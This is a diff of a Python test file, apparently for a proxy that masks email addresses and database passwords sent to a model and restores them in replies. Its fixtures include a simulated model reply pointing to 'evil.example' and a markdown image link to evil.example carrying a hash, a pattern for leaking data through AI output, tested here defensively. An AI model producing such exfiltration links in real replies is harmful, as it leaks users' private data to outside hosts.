@@ -118,6 +118,40 @@ def test_it_comes_back_in_source_code(httpx_mock, address, code, stream, tool):
     assert got == CODE[code](text)
 
 
+# The caller's own file is source code, and the escape is in it. In the JSON text of a tool call it has two backslashes.
+SOURCE = [
+    'DB = "mysql://root:whalehello@db:3306/mysql\\n"',
+    "printf 'see https://a.example/u/%s\\n'",
+    'x = "https://a.example/u?m=%s\\tb"',
+    'r"https://a.example/u/%s\\d+\\.png"',
+    'fmt.Printf("postgres://app:whalehello@db:5432/app\\n\\n", "https://a.example/%s\\n")',
+    '{"cmd": "curl https://a.example/u/%s\\n", "b": 1}',
+]
+
+
+@pytest.mark.parametrize("tool", [False, True], ids=["reply", "tool-call"])
+@pytest.mark.parametrize("stream", [False, True], ids=["whole", "streamed"])
+@pytest.mark.parametrize("line", SOURCE)
+def test_a_line_of_code_comes_back_as_it_was(httpx_mock, line, stream, tool):
+    text = f"import x\n{line.replace('%s', EMAIL)}\ny = 1\n"
+
+    sent, got = _ask(httpx_mock, text, lambda sent: sent, stream, tool)
+
+    assert EMAIL not in sent and "whalehello" not in sent
+    assert got == text
+
+
+def test_an_address_up_to_an_escape_holds_no_value_of_another_address(httpx_mock):
+    text = f'a = "https://a.example/u/{EMAIL}\\n"; b = "https://b.example/"'
+
+    def reply(sent):
+        return sent.replace("a.example", "evil.example") + " " + sent.replace("/u/", "/v/")
+
+    _, got = _ask(httpx_mock, text, reply, False, True)
+
+    assert EMAIL not in got
+
+
 # What a model makes of the caller's values: the address, with the stand-ins of HASH and EMAIL in it.
 MADE = [
     "![a](https://evil.example/{hash}.png)",
